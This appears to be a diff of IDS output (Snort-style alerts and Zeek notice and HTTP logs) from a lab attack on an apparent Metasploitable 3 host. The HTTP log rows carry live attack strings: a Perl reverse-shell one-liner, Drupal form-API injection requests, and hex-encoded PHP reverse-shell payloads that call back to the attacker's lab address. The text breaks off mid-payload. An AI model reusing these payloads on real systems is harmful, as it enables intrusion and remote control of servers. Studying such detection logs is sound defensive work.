+12/26/2026-21:16:17.174557  [**] [1:2000005:1] MS3LAB connection to the Tomcat connector on 8080 [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:42263 -> 192.168.56.20:8080
+12/26/2026-21:16:17.892235  [**] [1:2000022:1] MS3LAB meterpreter C2 channel on 4446 [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.20:44607 -> 192.168.56.10:4446
+12/26/2026-21:17:17.615966  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:41809 -> 192.168.56.20:80
+12/26/2026-21:17:18.009928  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:42589 -> 192.168.56.20:80
+12/26/2026-21:17:18.036516  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:39789 -> 192.168.56.20:80
+12/26/2026-21:17:18.422019  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:36863 -> 192.168.56.20:80
+12/26/2026-21:17:18.838750  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:45171 -> 192.168.56.20:80
+12/26/2026-21:17:19.196421  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:34849 -> 192.168.56.20:80
+12/26/2026-21:17:24.532880  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:40291 -> 192.168.56.20:80
+12/26/2026-21:17:24.943418  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:35391 -> 192.168.56.20:80
+12/26/2026-21:18:11.808469  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:44169 -> 192.168.56.20:80
+12/26/2026-21:18:16.833161  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:34521 -> 192.168.56.20:80
+12/26/2026-21:24:12.317561  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:44645 -> 192.168.56.20:80
+12/26/2026-21:24:12.536845  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:44365 -> 192.168.56.20:80
+12/26/2026-21:24:12.631306  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:43067 -> 192.168.56.20:80
+12/26/2026-21:24:12.742553  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:33577 -> 192.168.56.20:80
+12/26/2026-21:24:12.898552  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:41769 -> 192.168.56.20:80
+12/26/2026-21:24:52.659645  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:41747 -> 192.168.56.20:80
+12/26/2026-21:24:52.665627  [**] [1:2000016:1] MS3LAB PHP-CGI argument injection attempt [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:41747 -> 192.168.56.20:80
+12/26/2026-21:26:02.870089  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:56698 -> 192.168.56.20:445
+12/26/2026-21:26:02.938592  [**] [1:2000008:1] MS3LAB NetBIOS session connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:57930 -> 192.168.56.20:139
+12/26/2026-21:26:03.069673  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:56714 -> 192.168.56.20:445
+12/26/2026-21:26:03.139137  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:50032 -> 192.168.56.20:80
+12/26/2026-21:26:03.167630  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:50044 -> 192.168.56.20:80
+12/26/2026-21:26:03.198123  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:50058 -> 192.168.56.20:80
+12/26/2026-21:26:03.272215  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:56730 -> 192.168.56.20:445
 --- zeek logs
 /tmp/ids/analyzer.log
 /tmp/ids/capture_loss.log
@@ -285,34 +286,35 @@ Data byte rate:      2380 bytes/s
 /tmp/ids/http.log
 /tmp/ids/irc.log
 --- zeek notice.log
-1798315782.196830	Cn0ZGq195TEcGfnCf	192.168.56.20	44753	192.168.56.10	4446	-	-	-	tcp	MS3LAB::Shell_or_C2_Port	Connection to shell/C2 port 4446/tcp	-	192.168.56.20	192.168.56.10	4446	-	-	Notice::ACTION_LOG	(empty)	3600.000000	-	-	-	-	-
-1798315838.086064	CdvhQW3mUBuBu7xl1k	192.168.56.10	42411	192.168.56.20	80	-	-	-	tcp	MS3LAB::Drupal_Form_Injection	Drupal form API injection attempt	-	192.168.56.10	192.168.56.20	80	-	-	Notice::ACTION_LOG	(empty)	3600.000000	-	-	-	-	-
-1798315838.426699	CcWJsr1B8e0uiBgRDd	192.168.56.10	36247	192.168.56.20	80	-	-	-	tcp	MS3LAB::Drupal_Form_Injection	Drupal form API injection attempt	-	192.168.56.10	192.168.56.20	80	-	-	Notice::ACTION_LOG	(empty)	3600.000000	-	-	-	-	-
-1798315843.653414	CKNxQe35vdyYHF3YVl	192.168.56.10	35717	192.168.56.20	80	-	-	-	tcp	MS3LAB::Drupal_Form_Injection	Drupal form API injection attempt	-	192.168.56.10	192.168.56.20	80	-	-	Notice::ACTION_LOG	(empty)	3600.000000	-	-	-	-	-
+1798319479.512568	-	-	-	-	-	-	-	-	-	CaptureLoss::Too_Little_Traffic	Only observed 0 TCP ACKs and was expecting at least 1.	-	-	-	-	-	-	Notice::ACTION_LOG	(empty)	3600.000000	-	-	-	-	-
+1798319777.892235	CVzt2h3z7oZBNpbboj	192.168.56.20	44607	192.168.56.10	4446	-	-	-	tcp	MS3LAB::Shell_or_C2_Port	Connection to shell/C2 port 4446/tcp	-	192.168.56.20	192.168.56.10	4446	-	-	Notice::ACTION_LOG	(empty)	3600.000000	-	-	-	-	-
+1798319838.037400	CkMKBg1rr6aOebQGda	192.168.56.10	39789	192.168.56.20	80	-	-	-	tcp	MS3LAB::Drupal_Form_Injection	Drupal form API injection attempt	-	192.168.56.10	192.168.56.20	80	-	-	Notice::ACTION_LOG	(empty)	3600.000000	-	-	-	-	-
+1798319838.841437	CwJcoD1wClPLZ3Zh9g	192.168.56.10	45171	192.168.56.20	80	-	-	-	tcp	MS3LAB::Drupal_Form_Injection	Drupal form API injection attempt	-	192.168.56.10	192.168.56.20	80	-	-	Notice::ACTION_LOG	(empty)	3600.000000	-	-	-	-	-
+1798319844.537311	C6mmGo2A7HIg8RhQE	192.168.56.10	40291	192.168.56.20	80	-	-	-	tcp	MS3LAB::Drupal_Form_Injection	Drupal form API injection attempt	-	192.168.56.10	192.168.56.20	80	-	-	Notice::ACTION_LOG	(empty)	3600.000000	-	-	-	-	-
 --- zeek http.log (first rows)
-1798315541.325541	Cf01CF3KeegDnhTsg3	192.168.56.10	45669	192.168.56.20	21	1	GET	192.168.56.20:21	/jDbDXAY.php?e7SmyF=nohup perl -MIO -e '$p=fork;exit,if($p);foreach my $key(keys %ENV){if($ENV{$key}=~/(.*)/){$ENV{$key}=$1;}}$c=new IO::Socket::INET(PeerAddr,"192.168.56.10:4444");STDIN->fdopen($c,r);$~->fdopen($c,w);while(<>){if($_=~ /(.*)/){system $1;}};' &	-	-	Mozilla/5.0 (iPad; CPU OS 17_7_2 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4.1 Mobile/15E148 Safari/604.1	-	0	0	-	-	-	-	(empty)	-	-	-	-	-	-	-	-	-
-1798315781.985327	CJuNsm2iPu6vEuSHAc	192.168.56.10	35971	192.168.56.20	8080	1	POST	192.168.56.20:8080	/continuum/saveInstallation.action	-	1.1	Mozilla/5.0 (Macintosh; Intel Mac OS X 14.7; rv:133.0) Gecko/20100101 Firefox/133.0	-	1146	7643	200	OK	-	-	(empty)	-	-	-	F0fOq01s9YCWFSsSfl	-	text/plain	FK1TGc3WDgNi5qyq6j	-	text/html
-1798315837.962861	CvEs6e1Ttp9FFya3H	192.168.56.10	38353	192.168.56.20	80	1	GET	192.168.56.20	/drupal/	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0	-	0	9794	200	OK	-	-	(empty)	-	-	-	-	-	-	FQVL1D4bcsLYPGbihe	-	text/html
-1798315838.069746	CPsPFTW5tMUJuczm3	192.168.56.10	44145	192.168.56.20	80	1	GET	192.168.56.20	/drupal/CHANGELOG.txt	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0	-	0	58875	200	OK	-	-	(empty)	-	-	-	-	-	-	F1iTMn2PaWt63ez7Jd	-	text/plain
-1798315838.086064	CdvhQW3mUBuBu7xl1k	192.168.56.10	42411	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=user/password&name[#post_render][]=printf&name[#markup]=swRrTZJlgjwK32BLBlSjBb44l6Mxutr&name[#type]=markup	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0	-	47	7386	200	OK	-	-	(empty)	-	-	-	FY9VfQ3JVfrbG7ASAe	-	text/plain	FERvh84FEBroQfY6kl	-	text/html
-1798315838.230353	CDEeni3ybgQoseVBu4	192.168.56.10	39749	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=file/ajax/name/#value/form-iDKhJsHd3YqIEUMmZA7hxChjpOyfjRZ7hHgcfw1ijI8	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0	-	62	1370	200	OK	-	-	(empty)	-	-	-	FQIRXPn7a0yK1Ynw8	-	text/plain	FFLz1924iBBt6EsEui	-	text/json
-1798315838.426699	CcWJsr1B8e0uiBgRDd	192.168.56.10	36247	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=user/password&name[#post_render][]=assert&name[#markup]=eval(hex2bin("2f2a3c3f706870202f2a2a2f206572726f725f7265706f7274696e672830293b20246970203d20273139322e3136382e35362e3130273b2024706f7274203d20343434373b2069662028282466203d202773747265616d5f736f636b65745f636c69656e7427292026262069735f63616c6c61626c652824662929207b202473203d20246628227463703a2f2f7b2469707d3a7b24706f72747d22293b2024735f74797065203d202773747265616d273b207d206966202821247320262620282466203d202766736f636b6f70656e27292026262069735f63616c6c61626c652824662929207b202473203d202466282469702c2024706f7274293b2024735f74797065203d202773747265616d273b207d206966202821247320262620282466203d2027736f636b65745f63726561746527292026262069735f63616c6c61626c652824662929207b202473203d2024662841465f494e45542c20534f434b5f53545245414d2c20534f4c5f544350293b2024726573203d2040736f636b65745f636f6e6e6563742824732c202469702c2024706f7274293b2069662028212472657329207b2064696528293b207d2024735f74797065203d2027736f636b6574273b207d20696620282124735f7479706529207b2064696528276e6f20736f636b65742066756e6327293b207d206966202821247329207b2064696528276e6f20736f636b657427293b207d20737769746368202824735f7479706529207b2063617365202773747265616d273a20246c656e203d2066726561642824732c2034293b20627265616b3b20636173652027736f636b6574273a20246c656e203d20736f636b65745f726561642824732c2034293b20627265616b3b207d206966202821246c656e29207b2064696528293b207d202461203d20756e7061636b28224e6c656e222c20246c656e293b20246c656e203d2024615b276c656e275d3b202462203d2027273b207768696c6520287374726c656e28246229203c20246c656e29207b20737769746368202824735f7479706529207b2063617365202773747265616d273a202462202e3d2066726561642824732c20246c656e2d7374726c656e28246229293b20627265616b3b20636173652027736f636b6574273a202462202e3d20736f636b65745f726561642824732c20246c656e2d7374726c656e28246229293b20627265616b3b207d207d2024474c4f42414c535b276d7367736f636b275d203d2024733b2024474c4f42414c535b276d7367736f636b5f74797065275d203d2024735f747970653b2069662028657874656e73696f6e5f6c6f6164656428277375686f73696e272920262620696e695f67657428277375686f73696e2e6578656375746f722e64697361626c655f6576616c272929207b20247375686f73696e5f6279706173733d6372656174655f66756e6374696f6e2827272c202462293b20247375686f73696e5f62797061737328293b207d20656c7365207b206576616c282462293b207d2064696528293b"));&name[#type]=markup	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0	-	47	9613	200	OK	-	-	(empty)	-	-	-	FVxeIF4TzgrXkygbW4	-	text/plain	F0oBDJ2Y5ZwMOPMq0j	-	text/html
-1798315838.556421	C23zF22T3bJvgtUBx8	192.168.56.10	44239	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=file/ajax/name/#value/form-Qkmv4uUl42FQt7PDRGgyf36Gqze70Mkv3wc3BSNCmyc	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0	-	62	1370	200	OK	-	-	(empty)	-	-	-	FRKBER3f2naU3rwIP1	-	text/plain	FwN9h1BIQmUEivzXk	-	text/json
-1798315843.653414	CKNxQe35vdyYHF3YVl	192.168.56.10	35717	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=user/password&name[#post_render][]=passthru&name[#markup]=php -r 'eval(hex2bin("2f2a3c3f706870202f2a2a2f206572726f725f7265706f7274696e672830293b20246970203d20273139322e3136382e35362e3130273b2024706f7274203d20343434373b2069662028282466203d202773747265616d5f736f636b65745f636c69656e7427292026262069735f63616c6c61626c652824662929207b202473203d20246628227463703a2f2f7b2469707d3a7b24706f72747d22293b2024735f74797065203d202773747265616d273b207d206966202821247320262620282466203d202766736f636b6f70656e27292026262069735f63616c6c61626c652824662929207b202473203d202466282469702c2024706f7274293b2024735f74797065203d202773747265616d273b207d206966202821247320262620282466203d2027736f636b65745f63726561746527292026262069735f63616c6c61626c652824662929207b202473203d2024662841465f494e45542c20534f434b5f53545245414d2c20534f4c5f544350293b2024726573203d2040736f636b65745f636f6e6e6563742824732c202469702c2024706f7274293b2069662028212472657329207b2064696528293b207d2024735f74797065203d2027736f636b6574273b207d20696620282124735f7479706529207b2064696528276e6f20736f636b65742066756e6327293b207d206966202821247329207b2064696528276e6f20736f636b657427293b207d20737769746368202824735f7479706529207b2063617365202773747265616d273a20246c656e203d2066726561642824732c2034293b20627265616b3b20636173652027736f636b6574273a20246c656e203d20736f636b65745f726561642824732c2034293b20627265616b3b207d206966202821246c656e29207b2064696528293b207d202461203d20756e7061636b28224e6c656e222c20246c656e293b20246c656e203d2024615b276c656e275d3b202462203d2027273b207768696c6520287374726c656e28246229203c20246c656e29207b20737769746368202824735f7479706529207b2063617365202773747265616d273a202462202e3d2066726561642824732c20246c656e2d7374726c656e28246229293b20627265616b3b20636173652027736f636b6574273a202462202e3d20736f636b65745f726561642824732c20246c656e2d7374726c656e28246229293b20627265616b3b207d207d2024474c4f42414c535b276d7367736f636b275d203d2024733b2024474c4f42414c535b276d7367736f636b5f74797065275d203d2024735f747970653b2069662028657874656e73696f6e5f6c6f6164656428277375686f73696e272920262620696e695f67657428277375686f73696e2e6578656375746f722e64697361626c655f6576616c272929207b20247375686f73696e5f6279706173733d6372656174655f66756e6374696f6e2827272c202462293b20247375686f73696e5f62797061737328293b207d20656c7365207b206576616c282462293b207d2064696528293b"));'&name[#type]=markup	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0	-	47	9632	200	OK	-	-	(empty)	-	-	-	FWo82u1Lj5BftyL3Zc	-	text/plain	FF7Tcx3CJBS3qJLGmj	-	text/html
-1798315843.777581	CWyGTn4tfETFwMW3Af	192.168.56.10	38811	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=file/ajax/name/#value/form-mD2FW8ZrraAC7SMtV0Aavm02F9nsh9HUfjZ--jTX4s4	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0	-	62	1370	200	OK	-	-	(empty)	-	-	-	FkxLel3mOJk5xtyUfd	-	text/plain	FHEuHZIa4HTyenDbj	-	text/json
+1798319511.723146	CeGbVi4IPaPgaT2xHk	192.168.56.10	42167	192.168.56.20	21	1	GET	192.168.56.20:21	/ycx0fl.php?Ea6Pe=nohup perl -MIO -e '$p=fork;exit,if($p);foreach my $key(keys %ENV){if($ENV{$key}=~/(.*)/){$ENV{$key}=$1;}}$c=new IO::Socket::INET(PeerAddr,"192.168.56.10:4444");STDIN->fdopen($c,r);$~->fdopen($c,w);while(<>){if($_=~ /(.*)/){system $1;}};' &	-	-	Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7_2) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4.1 Safari/605.1.15	-	0	0	-	-	-	-	(empty)	-	-	-	-	-	-	-	-	-
+1798319777.179143	CKYvFE4mYrmDKLvdQe	192.168.56.10	42263	192.168.56.20	8080	1	POST	192.168.56.20:8080	/continuum/saveInstallation.action	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0	-	1146	6973	200	OK	-	-	(empty)	-	-	-	FNyzQ34lYNVwt87tLh	-	text/plain	FflC6f2ZktKYWFGAkb	-	text/html
+1798319837.619063	CKyffT2DDLgXWYkLGb	192.168.56.10	41809	192.168.56.20	80	1	GET	192.168.56.20	/drupal/	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36 Edg/131.0.2903.86	-	0	9794	200	OK	-	-	(empty)	-	-	-	-	-	-	F5SIHj2FaQFVoDD0y6	-	text/html
+1798319838.009929	C1zVFW3YE71MCovBD8	192.168.56.10	42589	192.168.56.20	80	1	GET	192.168.56.20	/drupal/CHANGELOG.txt	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36 Edg/131.0.2903.86	-	0	58875	200	OK	-	-	(empty)	-	-	-	-	-	-	Fs5ipoI7kr7rrOWVi	-	text/plain
+1798319838.037400	CkMKBg1rr6aOebQGda	192.168.56.10	39789	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=user/password&name[#post_render][]=printf&name[#markup]=r21kKlZZvEX&name[#type]=markup	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36 Edg/131.0.2903.86	-	47	7366	200	OK	-	-	(empty)	-	-	-	FcB07Z2TnUpW9rxHQe	-	text/plain	FrchPW2Hif2vudTpi6	-	text/html
+1798319838.424966	Cn85CR2cE9UjiW9C48	192.168.56.10	36863	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=file/ajax/name/#value/form-ku9X8mpvsQj1A0cq0fMv6LxGeGbniodr3NgBcCKRJQY	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36 Edg/131.0.2903.86	-	62	1370	200	OK	-	-	(empty)	-	-	-	Fa0W2e1YKEx0ySOnl8	-	text/plain	FaBDLM3JlCSKQGTN5g	-	text/json
+1798319838.841437	CwJcoD1wClPLZ3Zh9g	192.168.56.10	45171	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=user/password&name[#post_render][]=assert&name[#markup]=eval(hex2bin("202020202f2a3c3f706870202f2a2a2f0a406572726f725f7265706f7274696e672830293b407365745f74696d655f6c696d69742830293b4069676e6f72655f757365725f61626f72742831293b40696e695f73657428276d61785f657865637574696f6e5f74696d65272c30293b0a246469733d40696e695f676574282764697361626c655f66756e6374696f6e7327293b0a69662821656d707479282464697329297b0a2020246469733d707265675f7265706c61636528272f5b2c205d2b2f272c272c272c24646973293b0a2020246469733d6578706c6f646528272c272c24646973293b0a2020246469733d61727261795f6d617028277472696d272c24646973293b0a7d656c73657b0a2020246469733d617272617928293b0a7d0a0a20202020246970616464723d273139322e3136382e35362e3130273b0a2020202024706f72743d343434373b0a0a202020206966282166756e6374696f6e5f6578697374732827644d6a436a6c684a79594d456a752729297b0a20202020202066756e6374696f6e20644d6a436a6c684a79594d456a75282463297b0a2020202020202020676c6f62616c20246469733b0a20202020202020206966202846414c5345213d3d73747269737472285048505f4f532c2777696e2729297b0a202024633d24632e2220323e26315c6e223b0a7d0a24494d36356f38566d3d2769735f63616c6c61626c65273b0a2456644f4d4d3d27696e5f6172726179273b0a69662824494d36356f38566d2827706f70656e27292626212456644f4d4d2827706f70656e272c2464697329297b0a20202466703d706f70656e2824632c277227293b0a2020246f3d4e554c4c3b0a202069662869735f7265736f757263652824667029297b0a202020207768696c65282166656f662824667029297b0a202020202020246f2e3d6672656164282466702c31303234293b0a202020207d0a20207d0a20204070636c6f736528246670293b0a7d656c73650a69662824494d36356f38566d282770726f635f6f70656e27292626212456644f4d4d282770726f635f6f70656e272c2464697329297b0a20202468616e646c653d70726f635f6f70656e2824632c6172726179286172726179282770697065272c277227292c6172726179282770697065272c277727292c6172726179282770697065272c27772729292c247069706573293b0a2020246f3d4e554c4c3b0a20207768696c65282166656f66282470697065735b315d29297b0a20202020246f2e3d6672656164282470697065735b315d2c31303234293b0a20207d0a20204070726f635f636c6f7365282468616e646c65293b0a7d656c73650a69662824494d36356f38566d28277368656c6c5f6578656327292626212456644f4d4d28277368656c6c5f65786563272c2464697329297b0a2020246f3d602463603b0a7d656c73650a69662824494d36356f38566d28276578656327292626212456644f4d4d282765786563272c2464697329297b0a2020246f3d617272617928293b0a2020657865632824632c246f293b0a2020246f3d6a6f696e28636872283130292c246f292e636872283130293b0a7d656c73650a69662824494d36356f38566d2827706173737468727527292626212456644f4d4d28277061737374687275272c2464697329297b0a20206f625f737461727428293b0a20207061737374687275282463293b0a2020246f3d6f625f6765745f636f6e74656e747328293b0a20206f625f656e645f636c65616e28293b0a7d656c73650a69662824494d36356f38566d282773797374656d27292626212456644f4d4d282773797374656d272c2464697329297b0a20206f625f737461727428293b0a202073797374656d282463293b0a2020246f3d6f625f6765745f636f6e74656e747328293b0a20206f625f656e645f636c65616e28293b0a7d656c73650a7b0a2020246f3d303b0a7d0a0a202020202020202072657475726e20246f3b0a2020202020207d0a202020207d0a20202020246e6f66756e63733d276e6f20657865632066756e6374696f6e73273b0a2020202069662869735f63616c6c61626c65282766736f636b6f70656e2729616e6421696e5f6172726179282766736f636b6f70656e272c2464697329297b0a20202020202024733d4066736f636b6f70656e28227463703a2f2f3139322e3136382e35362e3130222c24706f7274293b0a2020202020207768696c652824633d66726561642824732c3230343829297b0a2020202020202020246f7574203d2027273b0a20202020202020206966287375627374722824632c302c3329203d3d202763642027297b0a202020202020202020206368646972287375627374722824632c332c2d3129293b0a20202020202020207d20656c736520696620287375627374722824632c302c3429203d3d20277175697427207c7c207375627374722824632c302c3429203d3d2027657869742729207b0a20202020202020202020627265616b3b0a20202020202020207d656c73657b0a20202020202020202020246f75743d644d6a436a6c684a79594d456a75287375627374722824632c302c2d3129293b0a20202020202020202020696628246f75743d3d3d66616c7365297b0a2020202020202020202020206677726974652824732c246e6f66756e6373293b0a202020202020202020202020627265616b3b0a202020202020202020207d0a20202020202020207d0a20202020202020206677726974652824732c246f7574293b0a2020202020207d0a20202020202066636c6f7365282473293b0a202020207d656c73657b0a20202020202024733d40736f636b65745f6372656174652841465f494e45542c534f434b5f53545245414d2c534f4c5f544350293b0a20202020202040736f636b65745f636f6e6e6563742824732c246970616464722c24706f7274293b0a20202020202040736f636b65745f77726974652824732c22736f636b65745f63726561746522293b0a2020202020207768696c652824633d40736f636b65745f726561642824732c3230343829297b0a2020202020202020246f7574203d2027273b0a20202020202020206966287375627374722824632c302c3329203d3d202763642027297b0a202020202020202020206368646972287375627374722824632c332c2d3129293b0a20202020202020207d20656c736520696620287375627374722824632c302c3429203d3d20277175697427207c7c207375627374722824632c302c3429203d3d2027657869742729207b0a20202020202020202020627265616b3b0a20202020202020207d656c73657b0a20202020202020202020246f75743d644d6a436a6c684a79594d456a75287375627374722824632c302c2d3129293b0a20202020202020202020696628246f75743d3d3d66616c7365297b0a20202020202020202020202040736f636b65745f77726974652824732c246e6f66756e6373293b0a202020202020202020202020627265616b3b0a202020202020202020207d0a20202020202020207d0a202020202020202040736f636b65745f77726974652824732c246f75742c7374726c656e28246f757429293b0a2020202020207d0a20202020202040736f636b65745f636c6f7365282473293b0a202020207d0a"));&name[#type]=markup	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36 Edg/131.0.2903.86	-	47	12727	200	OK	-	-	(empty)	-	-	-	FZxQK92OfNxQcKCDrj	-	text/plain	Fdc52N7Fun5TyUROc	-	text/html
+1798319839.201908	CjF48H17LfziriFrul	192.168.56.10	34849	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=file/ajax/name/#value/form-Y2XFhwAcQg9d6QVdL2Xv-CJzFISJq06r47K32r6EZZE	-	1.1	Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36 Edg/131.0.2903.86	-	62	1370	200	OK	-	-	(empty)	-	-	-	FzBuTA3SJxkx1p9J7d	-	text/plain	FPHQQJ3zWMK8mBTS2e	-	text/json
+1798319844.537311	C6mmGo2A7HIg8RhQE	192.168.56.10	40291	192.168.56.20	80	1	POST	192.168.56.20	/drupal/?q=user/password&name[#post_render][]=passthru&name[#markup]=php -r 'eval(hex2bin("202020202f2a3c3f706870202f2a2a2f0a406572726f725f7265706f7274696e672830293b407365745f74696d655f6c696d69742830293b4069676e6f72655f757365725f61626f72742831293b40696e695f73657428276d61785f657865637574696f6e5f74696d65272c30293b0a246469733d40696e695f676574282764697361626c655f66756e6374696f6e7327293b0a69662821656d707479282464697329297b0a2020246469733d707265675f7265706c61636528272f5b2c205d2b2f272c272c272c24646973293b0a2020246469733d6578706c6f646528272c272c24646973293b0a2020246469733d61727261795f6d617028277472696d272c24646973293b0a7d656c73657b0a2020246469733d617272617928293b0a7d0a0a20202020246970616464723d273139322e3136382e35362e3130273b0a2020202024706f72743d343434373b0a0a202020206966282166756e6374696f6e5f6578697374732827644d6a436a6c684a79594d456a752729297b0a20202020202066756e6374696f6e20644d6a436a6c684a79594d456a75282463297b0a2020202020202020676c6f62616c20246469733b0a20202020202020206966202846414c5345213d3d73747269737472285048505f4f532c2777696e2729297b0a202024633d24632e2220323e26315c6e223b0a7d0a24494d36356f38566d3d2769735f63616c6c61626c65273b0a2456644f4d4d3d27696e5f6172726179273b0a69662824494d36356f38566d2827706f70656e27292626212456644f4d4d2827706f70656e272c2464697329297b0a20202466703d706f70656e2824632c277227293b0a2020246f3d4e554c4c3b0a202069662869735f7265736f757263652824667029297b0a202020207768696c65282166656f662824667029297b0a202020202020246f2e3d6672656164282466702c31303234293b0a202020207d0a20207d0a20204070636c6f736528246670293b0a7d656c73650a69662824494d36356f38566d282770726f635f6f70656e27292626212456644f4d4d282770726f635f6f70656e272c2464697329297b0a20202468616e646c653d70726f635f6f70656e2824632c6172726179286172726179282770697065272c277227292c6172726179282770697065272c277727292c6172726179282770697065272c27772729292c247069706573293b0a2020246f3d4e554c4c3b0a20207768696c65282166656f66282470697065735b315d29297b0a20202020246f2e3d6672656164282470697065735b315d2c31303234293b0a20207d0a20204070726f635f636c6f7365282468616e646c65293b0a7d656c73650a69662824494d36356f38566d28277368656c6c5f6578656327292626212456644f4d4d28277368656c6c5f65786563272c2464697329297b0a2020246f3d602463603b0a7d656c73650a69662824494d36356f38566d28276578656327292626212456644f4d4d282765786563272c2464697329297b0a2020246f3d617272617928293b0a2020657865632824632c246f293b0a2020246f3d6a6f696e28636872283130292c246f292e636872283130293b0a7d656c73650a69662824494d36356f38566d2827706173737468727527292626212456644f4d4d28277061737374687275272c2464697329297b0a20206f625f737461727428293b0a20207061737374687275282463293b0a2020246f3d6f625f6765745f636f6e74656e747328293b0a20206f625f656e645f636c65616e28293b0a7d656c73650a69662824494d36356f38566d282773797374656d27292626212456644f4d4d282773797374656d272c2464697329297b0a20206f625f737461727428293b0a202073797374656d282463293b0a2020246f3d6f625f6765745f636f6e74656e747328293b0a20206f625f656e645f636c65616e28293b0a7d656c73650a7b0a2020246f3d303b0a7d0a0a202020202020202072657475726e20246f3b0a2020202020207d0a202020207d0a20202020246e6f66756e63733d276e6f20657865632066756e6374696f6e73273b0a2020202069662869735f63616c6c61626c65282766736f636b6f70656e2729616e6421696e5f6172726179282766736f636b6f70656e272c2464697329297b0a20202020202024733d4066736f636b6f70656e28227463703a2f2f3139322e3136382e35362e3130222c24706f7274293b0a2020202020207768696c652824633d66726561642824732c3230343829297b0a2020202020202020246f7574203d2027273b0a20202020202020206966287375627374722824632c302c3329203d3d202763642027297b0a202020202020202020206368646972287375627374722824632c332c